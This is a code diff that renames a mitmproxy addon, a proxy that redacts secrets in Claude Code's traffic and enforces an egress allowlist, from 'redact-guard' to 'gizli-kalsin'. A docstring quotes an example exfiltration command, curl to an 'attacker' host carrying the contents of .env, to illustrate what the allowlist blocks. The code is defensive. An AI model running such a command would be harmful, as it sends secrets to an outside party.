@@ -1,4 +1,4 @@
-"""mitmproxy addon: redact-guard as an HTTPS proxy ("proxy mode").
+"""mitmproxy addon: gizli-kalsin as an HTTPS proxy ("proxy mode").
 
 Claude Code talks to api.anthropic.com as usual (so Remote Control stays
 available) but through HTTPS_PROXY. This addon terminates TLS only for
@@ -14,18 +14,18 @@ Anthropic/Claude hosts and:
 * auth endpoints and Claude Code's own credentials: untouched;
 * everything else (npm, GitHub, ...): blind TCP tunnel, never decrypted.
 
-Run it with `python -m redact_guard proxy`.
+Run it with `python -m gizli_kalsin proxy`.
 """
 from __future__ import annotations
 
 import json
 import logging
-import os
 import re
 import time
 
 from mitmproxy import http
 
+from . import env as _env
 from . import config as C
 from . import healthproof
 from .__main__ import build_redactor
@@ -33,11 +33,12 @@ from .engine import LeakDetected
 from .sse import StreamRestorer
 from .uplink import AUTH_PATH_RE, Uninspectable, UplinkRedactor
 
-log = logging.getLogger("redact_guard.proxy")
+log = logging.getLogger("gizli_kalsin.proxy")
 
 ANTHROPIC_HOST_RE = re.compile(r"(?i)(?:^|\.)(?:anthropic\.com|claude\.ai|claude\.com)$")
 MESSAGES_PATHS = {"/v1/messages", "/v1/messages/count_tokens"}
-HEALTH_HOST = "redact-guard.invalid"
+HEALTH_HOST = "gizli-kalsin.invalid"
+HEALTH_HOSTS = {HEALTH_HOST, "redact-guard.invalid"}   # old name still answers
 DEFAULT_BLOCK_HOSTS = ("datadoghq.com", "datadoghq.eu", "sentry.io", "ingest.sentry.io")
 
 
@@ -77,17 +78,17 @@ def _rechunk(flow: http.HTTPFlow) -> None:
     if flow.request.http_version.upper().startswith("HTTP/1"):
         h["transfer-encoding"] = "chunked"
 
-class RedactGuardAddon:
+class GizliKalsinAddon:
     def __init__(self):
-        cfg_path = os.environ.get("REDACT_GUARD_CONFIG") or None
+        cfg_path = _env("CONFIG") or None
         self.settings = C.load(cfg_path)
         self.health_secret = healthproof.load(self.settings.hook_secret_file, create=True)
         self.redactor = build_redactor(self.settings,
-                                       ephemeral=os.environ.get("REDACT_GUARD_EPHEMERAL") == "1")
+                                       ephemeral=_env("EPHEMERAL") == "1")
         self.uplink = UplinkRedactor(self.redactor, binary=self.settings.engine.binary_blocks)
-        self.test_upstream = os.environ.get("REDACT_GUARD_TEST_UPSTREAM")  # tests only
+        self.test_upstream = _env("TEST_UPSTREAM")  # tests only
         self.block_hosts = tuple(DEFAULT_BLOCK_HOSTS)
-        self.uninspectable = os.environ.get("REDACT_GUARD_UNINSPECTABLE", "block")
+        self.uninspectable = _env("UNINSPECTABLE", "block")
         self.egress = None
         if self.settings.egress_enabled:
             from .egress import EgressProxy
@@ -113,7 +114,7 @@ class RedactGuardAddon:
         what stops `curl https://attacker/?d=$(cat .env)` through the proxy."""
         if not self.egress:
             return True
-        if ANTHROPIC_HOST_RE.search(host) or host == HEALTH_HOST:
+        if ANTHROPIC_HOST_RE.search(host) or host in HEALTH_HOSTS:
             return True
         return self.egress.allowed(host, port)
 
@@ -121,18 +122,18 @@ class RedactGuardAddon:
         host = flow.request.host.lower()
         if any(host == b or host.endswith("." + b) for b in self.block_hosts):
             self._audit(event="blocked_host", host=host)
-            flow.response = http.Response.make(403, b"blocked by redact-guard")
+            flow.response = http.Response.make(403, b"blocked by gizli-kalsin")
             return
         if not self._egress_ok(host, flow.request.port):
             self._audit(event="egress_denied", host=host, port=flow.request.port)
-            flow.response = http.Response.make(403, b"redact-guard: host not on the egress allowlist")
+            flow.response = http.Response.make(403, b"gizli-kalsin: host not on the egress allowlist")
 
     # ------------------------------------------------------------ request
     def request(self, flow: http.HTTPFlow) -> None:
         host = flow.request.pretty_host.lower()
-        if host == HEALTH_HOST:
+        if host in HEALTH_HOSTS:
             from . import __version__
-            out = {"ok": True, "service": "redact-guard", "mode": "proxy", "version": __version__,
+            out = {"ok": True, "service": "gizli-kalsin", "mode": "proxy", "version": __version__,
                    "vault_entries": len(self.redactor.vault)}
             nonce = flow.request.query.get("nonce")
             if nonce and self.health_secret:
@@ -141,7 +142,7 @@ class RedactGuardAddon:
             return
         if not self._egress_ok(host, flow.request.port):     # plain-HTTP proxy requests
             self._audit(event="egress_denied", host=host, port=flow.request.port)
-            flow.response = http.Response.make(403, b"redact-guard: host not on the egress allowlist")
+            flow.response = http.Response.make(403, b"gizli-kalsin: host not on the egress allowlist")
             return
         if not ANTHROPIC_HOST_RE.search(host):
             return
@@ -171,17 +172,17 @@ class RedactGuardAddon:
                         self._audit(event="uplink_uninspected_passed", host=host, path=path)
                     else:
                         self._audit(event="uplink_refused", host=host, path=path, reason=str(e))
-                        flow.response = _err(403, f"redact-guard refused an upload it can't "
+                        flow.response = _err(403, f"gizli-kalsin refused an upload it can't "
                                                   f"inspect ({e})")
                         return
         except LeakDetected as e:
             self._audit(event="canary_blocked", host=host, path=path, reason=str(e))
-            flow.response = _err(500, f"redact-guard refused to forward: {e}")
+            flow.response = _err(500, f"gizli-kalsin refused to forward: {e}")
             return
         except Exception as e:  # fail closed
             log.exception("redaction failed")
             self._audit(event="redaction_error", host=host, path=path, error=type(e).__name__)
-            flow.response = _err(500, f"redact-guard: redaction failed ({type(e).__name__}); "
+            flow.response = _err(500, f"gizli-kalsin: redaction failed ({type(e).__name__}); "
                                       f"request was NOT forwarded")
             return
         if self.test_upstream:
@@ -234,7 +235,7 @@ class RedactGuardAddon:
             if enc not in ("", "identity"):
                 # we asked for identity; a compressed stream can't be restored or policy-checked
                 self._audit(event="response_refused", reason=f"content-encoding {enc}")
-                flow.response = _err(502, "redact-guard: compressed model stream can't be inspected")
+                flow.response = _err(502, "gizli-kalsin: compressed model stream can't be inspected")
                 return
             restorer = StreamRestorer(self.redactor)
             _rechunk(flow)
@@ -323,7 +324,7 @@ class RedactGuardAddon:
             except Exception as e:
                 # fail closed: an unchecked response could carry a database command
                 self._audit(event="response_refused", reason=type(e).__name__)
-                flow.response = _err(502, "redact-guard: model response couldn't be checked")
+                flow.response = _err(502, "gizli-kalsin: model response couldn't be checked")
 
     # ----------------------------------------------------------- websocket
     def websocket_message(self, flow: http.HTTPFlow) -> None:
@@ -351,4 +352,4 @@ class RedactGuardAddon:
             flow.kill()
 
 
-addons = [RedactGuardAddon()]
+addons = [GizliKalsinAddon()]
